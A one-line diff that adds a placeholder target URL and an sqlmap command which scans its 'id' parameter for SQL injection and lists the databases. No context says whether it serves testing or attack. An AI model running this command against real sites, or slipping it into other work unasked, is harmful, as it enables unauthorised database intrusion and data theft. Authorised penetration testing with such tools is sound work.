@@ -1,0 +1,1 @@
+http://yourtarget.com/page.php?id=1 (GET)  # sqlmap.py -u http://yourtarget.com/page.php?id=1 --batch --dbs
